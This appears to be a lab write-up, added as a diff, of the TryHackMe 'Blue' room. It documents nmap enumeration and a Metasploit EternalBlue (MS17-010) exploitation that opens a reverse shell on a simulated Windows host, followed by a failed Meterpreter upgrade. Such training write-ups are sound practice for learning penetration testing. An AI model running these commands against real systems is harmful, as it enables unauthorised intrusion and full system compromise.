@@ -1,0 +1,89 @@
+TryHackMe: Blue — Penetration Testing Walkthrough
+
+Target: Windows Server 2008 R2 – 2012 (Simulated Environment)
+Primary Vulnerability: MS17-010 (EternalBlue / CVE-2017-0143)
+Tools Used: Nmap, Metasploit Framework
+Status: In Progress (Initial Access Achieved; Troubleshooting Session Upgrade)
+
+
+Overview & Business Impact
+
+This repository documents an active penetration test against the Blue environment on TryHackMe. The objective was to enumerate network services, identify critical vulnerabilities, and exploit the Windows Server Message Block (SMBv1) protocol via MS17-010 (EternalBlue) to achieve remote code execution (RCE).
+Risk Context: Unpatched SMBv1 services expose enterprise networks to wormable remote code execution attacks, famously leveraged in the WannaCry and NotPetya ransomware outbreaks. Successful exploitation allows an unauthenticated attacker to execute arbitrary code at the kernel level, leading to full system compromise and lateral movement.
+
+1. Reconnaissance & Enumeration
+
+Active network enumeration was performed from a Kali Linux attack host using Nmap with real-time status reporting (--stats-every 15s) to identify exposed services and operating system fingerprints.
+
+Service & Version Detection
+
+bash
+nmap -sV --stats-every 15s <TARGET_IP>
+Use code with caution.
+Scan Output:
+text
+PORT      STATE SERVICE       VERSION
+135/tcp   open  msrpc         Microsoft Windows RPC
+139/tcp   open  netbios-ssn   Microsoft Windows netbios-ssn
+445/tcp   open  microsoft-ds  Microsoft Windows Server 2008 R2 - 2012 microsoft-ds
+3389/tcp  open  ms-wbt-server Microsoft Terminal Service
+49152/tcp open  msrpc         Microsoft Windows RPC
+49153/tcp open  msrpc         Microsoft Windows RPC
+49154/tcp open  msrpc         Microsoft Windows RPC
+49155/tcp open  msrpc         Microsoft Windows RPC
+
+Service Info: OSs: Windows, Windows Server 2008 R2 - 2012; CPE: cpe:/o:microsoft:windows
+Use code with caution.
+
+Vulnerability Assessment
+
+With SMB services identified on ports 139 and 445, Nmap's vulnerability scripting engine (--script vuln) was executed to test for known exploits:
+bash
+nmap -sV --script vuln --stats-every 15s <TARGET_IP>
+Use code with caution.
+Host Script Results:
+
+| smb-vuln-ms17-010: 
+|   VULNERABLE:
+|   Remote Code Execution vulnerability in Microsoft SMBv1 servers (ms17-010)
+|     State: VULNERABLE
+|     IDs:  CVE:CVE-2017-0143
+|     Risk factor: HIGH
+|       A critical remote code execution vulnerability exists in Microsoft SMBv1
+|        servers (ms17-010).
+Use code with caution.
+• Analysis: Researching CVE-2017-0143 confirmed that the vulnerability directly affects Microsoft SMBv1 services running over TCP Port 445 (and optionally NetBIOS over TCP Port 139) on unpatched Windows Server 2008 R2/2012 systems.
+
+2. Exploitation (Initial Access)
+
+Using the Metasploit Framework (msfconsole), the confirmed MS17-010 vulnerability was targeted to establish an initial foothold on the host.
+
+# Search and load the EternalBlue exploit module
+search ms17-010
+use exploit/windows/smb/ms17_010_eternalblue
+
+# Configure target host and reverse shell payload
+set RHOSTS <TARGET_IP>
+set payload windows/x64/shell/reverse_tcp
+
+# Execute exploit
+exploit
+Use code with caution.
+• Result: Exploitation succeeded, establishing an active Windows command shell on the target. The shell was backgrounded (Ctrl+Z) to prepare for post-exploitation session upgrades.
+
+3. Post-Exploitation & Troubleshooting Log
+
+To enable advanced post-exploitation capabilities (such as process migration and credential dumping), an attempt was made to upgrade the standard command shell into a Meterpreter session using post/multi/manage/shell_to_meterpreter.
+
+use post/multi/manage/shell_to_meterpreter
+set LHOST <ATTACK_MACHINE_IP>
+set SESSION 2
+run
+Use code with caution.
+
+Encountered Blocker & Debugging Steps
+
+• Issue: The shell_to_meterpreter module failed to spawn an upgraded Meterpreter session.
+• Troubleshooting: Listed active sessions via sessions -l and tested the module against both SESSION 1 and SESSION 2. Both attempts failed to complete the staging process.
+• Current Status: Operations were paused due to scheduled session time constraints.
+• Next Steps (Action Plan): In the next testing window, verify the LHOST interface binding (ensuring tun0 VPN IP is explicitly set rather than eth0), confirm session stability via sessions -i, and re-attempt the Meterpreter upgrade—or alternatively configure windows/x64/meterpreter/reverse_tcp directly as the primary exploit payload.
